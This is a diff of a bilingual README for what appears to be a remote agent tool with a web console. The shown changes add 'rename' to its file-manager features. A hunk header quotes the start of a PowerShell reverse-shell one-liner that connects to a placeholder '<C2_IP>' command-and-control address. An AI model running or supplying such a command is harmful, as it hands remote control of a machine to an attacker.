@@ -262,7 +262,7 @@ powershell -NoProfile -Command "$c=New-Object Net.Sockets.TCPClient('<C2_IP>',88
 - 顶栏：切换 Agent、授权模式、Command（直连命令）、Files（文件管理）、Controls（主题/授权/会话控制）。
 - 左侧：**Agent 列表** + 其二**会话列表**（新建 / 切换 / 关闭，运行中显示状态）。
 - 聊天区：SSE 流式输出、工具结果块、授权弹窗、停止/重置。
-- 文件管理：真实绝对路径（经 `get_cwd` 解析）、进入目录、新建/删除/复制/移动、上传/下载。
+- 文件管理：真实绝对路径（经 `get_cwd` 解析）、进入目录、新建/重命名/删除/复制/移动、上传/下载。
 
 主要接口：`/api/config`、`/api/agents`、`/api/agents/switch`、`/api/sessions*`、`/api/history`、
 `/api/send`、`/api/chat-stream`(SSE)、`/api/set-auth`、`/api/authorize-execute`、`/api/stop`、`/api/reset`、
@@ -573,7 +573,7 @@ At an authorization prompt: `/y` allow, `/n` deny, `/auth 0|1|2` switch mode and
 - Top bar: agent switch, auth mode, Command (direct shell), Files (file manager), Controls (theme/auth/session).
 - Left: **agent list** + the agent's **session list** (new / switch / close, with running state).
 - Chat: SSE streaming, tool-result blocks, authorization popup, stop/reset.
-- File manager: real absolute path (resolved via `get_cwd`), navigate, create/delete/copy/move, upload/download.
+- File manager: real absolute path (resolved via `get_cwd`), navigate, create/rename/delete/copy/move, upload/download.
 
 Main endpoints: `/api/config`, `/api/agents`, `/api/agents/switch`, `/api/sessions*`, `/api/history`,
 `/api/send`, `/api/chat-stream` (SSE), `/api/set-auth`, `/api/authorize-execute`, `/api/stop`, `/api/reset`,
